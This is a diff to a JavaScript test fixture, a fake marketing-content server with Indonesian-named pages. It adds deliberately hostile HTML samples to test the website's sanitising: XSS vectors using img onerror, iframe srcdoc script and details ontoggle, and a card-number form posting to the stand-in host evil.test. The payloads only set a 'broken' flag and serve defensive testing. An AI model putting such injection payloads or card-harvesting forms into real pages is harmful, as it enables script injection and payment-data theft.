@@ -80,6 +80,15 @@ const page = (kind, slug, brand, title, summary, html, extra = {}) => ({
   published_at: PUBLISHED, updated_at: UPDATED, ...extra, seo: { title: '', description: '', image: '', index: true, ...extra.seo },
 });
 
+/** Marketing never sends these, and they are in no list. But the website may not trust it blindly. */
+const HOSTILE = Object.entries({
+  'gambar-jahat': '<p>Halo</p><img src="/x" alt=">" onerror="window.broken = 1">',
+  'bingkai-jahat': '<p>Halo</p><iframe title="x"srcdoc="<script>parent.broken = 1</script>"></iframe>',
+  'rincian-jahat': '<p>Halo</p><details title=">" open ontoggle="window.broken = 1"><summary>Halo</summary></details>',
+  'barang-asing': '<style>body { display: none }</style><p style="position: fixed">Atribut onclick= dan javascript: hanya teks di sini.</p>'
+    + '<form action="https://evil.test"><input name="kartu"></form><iframe src="https://evil.test/embed/abcdef"></iframe><button>Bayar</button>',
+}).flatMap(([slug, html]) => ['landing', 'article'].map((kind) => page(kind, slug, 'zero', 'Bukan dari Marketing', '', html, { topic: kind === 'article' ? 'healthy-eating' : null })));
+
 export const PREVIEW_TOKEN = 'pratinjau-uji.abcdefgh12345678';
 
 /** Starts the server. Change `state` during a test to make something go wrong. */
@@ -132,10 +141,14 @@ export const startFakeMarketing = async (port = 0) => {
       const file = await readFile(new URL(MEDIA[path.slice(7)], MEDIA_ROOT));
       return send(200, file, path.endsWith('.png') ? 'image/png' : 'image/jpeg');
     }
+    const kind = url.searchParams.get('kind');
+    const slug = url.searchParams.get('slug');
     state.requests.push(`${request.method} ${path}${url.search}`);
     if (state.mode === 'slow') return setTimeout(() => send(200, { ok: true }), 6000);
     if (state.mode === 'down') return send(502, '<h1>Bad gateway</h1>', 'text/html');
     if (state.mode === 'broken') return send(200, '{"ok":true,"page":{"kind":"landing"', 'application/json');
+    if (state.mode === 'empty') return send(200, { ok: true });
+    if (state.mode === 'huge') return send(200, { ok: true, page: { kind, slug, html: 'x'.repeat(60e6) }, pages: [], url: 'https://zerofoods.id/' });
     if (path === '/collect' && request.method === 'POST') {
       let body = '';
       for await (const chunk of request) body += chunk;
@@ -143,11 +156,9 @@ export const startFakeMarketing = async (port = 0) => {
       state.origins.push(`${request.headers.origin || ''} ${request.headers['content-type']}`);
       return send(204, null);
     }
-    const kind = url.searchParams.get('kind');
-    const slug = url.searchParams.get('slug');
     if (path === '/page') {
       if (state.gone.has(slug)) return send(410, { ok: false, gone: true });
-      const found = state.missing.has(slug) ? null : pages().find((item) => item.kind === kind && item.slug === slug);
+      const found = state.missing.has(slug) ? null : [...pages(), ...HOSTILE].find((item) => item.kind === kind && item.slug === slug);
       return found ? send(200, { ok: true, page: found }) : send(404, { ok: false });
     }
     if (path === '/pages') {
